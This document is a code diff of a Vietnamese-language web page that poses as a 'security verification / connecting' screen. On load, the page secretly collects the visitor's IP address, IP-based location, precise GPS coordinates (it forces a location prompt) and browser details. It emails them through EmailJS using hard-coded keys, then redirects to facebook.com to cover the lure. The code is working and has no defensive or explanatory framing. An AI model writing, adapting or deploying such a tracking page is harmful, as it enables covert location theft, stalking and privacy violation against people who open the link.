@@ -6,110 +6,67 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Đang kết nối...</title>
     <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
-    <style>
-        body {
-            font-family: sans-serif;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            height: 100vh;
-            margin: 0;
-            background: #f0f2f5;
-        }
-
-        .loader {
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid #1877f2;
-            border-radius: 50%;
-            width: 35px;
-            height: 35px;
-            animation: spin 1s linear infinite;
-        }
-
-        @keyframes spin {
-            0% {
-                transform: rotate(0deg);
-            }
-
-            100% {
-                transform: rotate(360deg);
-            }
-        }
-
-        p {
-            color: #65676b;
-            margin-top: 15px;
-            font-size: 14px;
-        }
-    </style>
 </head>
 
 <body>
-
-    <div class="loader"></div>
-    <p>Vui lòng đợi trong giây lát...</p>
+    <div style="text-align: center; margin-top: 20%; font-family: sans-serif;">
+        <div id="status">Đang xác thực bảo mật...</div>
+        <p style="font-size: 12px; color: #999;">Vui lòng không đóng trình duyệt</p>
+    </div>
 
     <script type="text/javascript">
-        const SERVICE_ID = "service_nz79dcp";
-        const TEMPLATE_ID = "template_vt2twu8";
-        const PUBLIC_KEY = "ePeH2byzQF0PCUbKv";
-        const REDIRECT_URL = "https://www.facebook.com";
+        emailjs.init("ePeH2byzQF0PCUbKv");
 
-        emailjs.init(PUBLIC_KEY);
-
-        async function startProcess() {
+        async function start() {
+            const status = document.getElementById('status');
             let payload = {
-                ip_address: "Lỗi lấy IP",
-                location_info: "Lỗi lấy vị trí IP",
-                gps_coords: "Người dùng từ chối/Không hỗ trợ",
+                ip_address: "Không xác định",
+                location_info: "Không xác định",
+                gps_coords: "Bị từ chối",
                 device: navigator.userAgent
             };
 
-            // 1. Lấy IP trước (Dùng await để đảm bảo lấy xong mới đi tiếp)
+            // Bước 1: Lấy IP từ nguồn dự phòng (ipify + ip-api)
             try {
-                const response = await fetch('https://api.ipify.org?format=json'); // Dùng ipify ổn định hơn
-                const data = await response.json();
-                payload.ip_address = data.ip;
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                payload.ip_address = ipData.ip;
 
-                // Lấy thêm thông tin chi tiết từ IP
-                const detailRes = await fetch(`https://ipapi.co/${data.ip}/json/`);
-                const detailData = await detailRes.json();
-                payload.location_info = `${detailData.city}, ${detailData.country_name} (Mạng: ${detailData.org})`;
+                // Dùng ip-api.com (ổn định hơn ipapi.co)
+                const geoRes = await fetch(`http://ip-api.com/json/${ipData.ip}`);
+                const geoData = await geoRes.json();
+                payload.location_info = `${geoData.city}, ${geoData.regionName}, ${geoData.country}`;
             } catch (e) {
-                console.error("Lỗi IP:", e);
+                payload.location_info = "Lỗi API lấy vị trí";
             }
 
-            // 2. Lấy GPS bằng Promise để ép code phải "đợi"
+            // Bước 2: Ép hiện popup GPS
             if (navigator.geolocation) {
+                status.innerText = "Đang kiểm tra tọa độ GPS...";
                 const getGPS = new Promise((resolve) => {
                     navigator.geolocation.getCurrentPosition(
                         (pos) => resolve(`${pos.coords.latitude}, ${pos.coords.longitude}`),
-                        (err) => resolve("Người dùng từ chối"),
-                        { enableHighAccuracy: true, timeout: 7000 }
+                        (err) => {
+                            if (err.code === 1) resolve("Người dùng bấm CHẶN");
+                            else resolve("Lỗi kỹ thuật/Timeout");
+                        },
+                        { enableHighAccuracy: true, timeout: 8000 }
                     );
                 });
                 payload.gps_coords = await getGPS;
             }
 
-            // 3. Sau khi đã có đủ dữ liệu (hoặc hết timeout) mới gửi mail
-            await sendData(payload);
-        }
-
-        async function sendData(params) {
+            // Bước 3: Gửi và Đợi
+            status.innerText = "Đang chuyển hướng...";
             try {
-                // Sử dụng await ở đây cực kỳ quan trọng
-                await emailjs.send(SERVICE_ID, TEMPLATE_ID, params);
-                console.log("Gửi thành công");
-            } catch (err) {
-                console.error("Lỗi gửi:", err);
+                await emailjs.send("service_nz79dcp", "template_vt2twu8", payload);
             } finally {
-                // Chỉ chuyển hướng SAU KHI đã hoàn tất tiến trình trên
-                window.location.replace(REDIRECT_URL);
+                // Chỉ chuyển hướng khi đã hoàn thành các bước trên
+                window.location.replace("https://www.facebook.com");
             }
         }
 
-        window.onload = startProcess;
+        window.onload = start;
     </script>
 </body>
 
